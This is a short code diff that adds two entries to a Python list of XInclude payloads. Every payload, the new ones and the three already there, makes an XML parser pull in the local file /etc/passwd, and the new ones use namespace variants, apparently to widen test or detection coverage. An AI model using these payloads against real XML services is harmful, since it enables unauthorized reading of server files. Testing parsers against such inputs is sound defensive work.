@@ -202,6 +202,8 @@ xinclude_payloads = [
     '<r><xi:include xmlns:xi="http://www.w3.org/2001/XInclude" href="file:///etc/passwd"/></r>',
     '<xi:include href="file:///etc/passwd"/>',
     '<Xi:include xmlns:Xi="http://www.w3.org/2001/XInclude" href="file:///etc/passwd"/>',
+    '<x:include xmlns:x="http://www.w3.org/2003/XInclude" href="file:///etc/passwd"/>',
+    '<r xmlns="http://www.w3.org/2003/XInclude"><include parse="text" href="file:///etc/passwd"/></r>',
 ]
 
 
